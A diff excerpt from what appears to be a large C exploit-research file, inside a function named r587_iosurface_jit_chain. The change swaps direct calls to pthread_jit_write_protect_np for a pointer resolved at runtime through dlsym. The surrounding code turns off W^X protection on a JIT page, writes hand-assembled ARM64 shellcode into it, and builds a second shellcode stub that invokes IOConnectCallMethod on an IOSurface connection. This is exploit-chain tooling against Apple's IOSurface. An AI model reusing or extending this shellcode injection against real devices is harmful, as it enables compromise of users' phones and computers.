@@ -44203,12 +44203,13 @@ void r587_iosurface_jit_chain(void) {
     }
 
     /* Write test shellcode: return 0x587587 */
-    pthread_jit_write_protect_np(0); /* Disable W^X — allow writes to JIT page */
+    void (*jit_wp)(int) = (void (*)(int))dlsym(RTLD_DEFAULT, "pthread_jit_write_protect_np");
+    if (jit_wp) jit_wp(0);
     uint32_t *code = (uint32_t *)jit_page;
     int ci = 0;
     ci = arm64_load_imm64(code, ci, 0, 0x587587); /* MOV X0, #0x587587 */
     code[ci++] = arm64_ret();
-    pthread_jit_write_protect_np(1); /* Re-enable W^X */
+    if (jit_wp) jit_wp(1);
     sys_icache_invalidate(jit_page, 0x4000);
 
     /* Test JIT execution */
@@ -44436,7 +44437,7 @@ void r587_iosurface_jit_chain(void) {
                         /* Shellcode: IOConnectCallMethod(conn, 6, [surfid,0], 2,
                            NULL, 0, &scalar_out, &cnt, NULL, &sz)
                            Return scalar_out[0] */
-                        pthread_jit_write_protect_np(0);
+                        if (jit_wp) jit_wp(0);
                         uint32_t *sc = (uint32_t *)((uint8_t *)jit_page + 0x200);
                         int si2 = 0;
 
@@ -44515,7 +44516,7 @@ void r587_iosurface_jit_chain(void) {
                         sc[si2++] = arm64_ldp_post(29, 30, 31, 0x60); /* LDP X29,X30,[SP],#0x60 */
                         sc[si2++] = arm64_ret();
 
-                        pthread_jit_write_protect_np(1);
+                        if (jit_wp) jit_wp(1);
                         sys_icache_invalidate((uint8_t *)jit_page + 0x200, 0x200);
 
                         rlog("Shellcode: %d instructions at %p\n", si2,
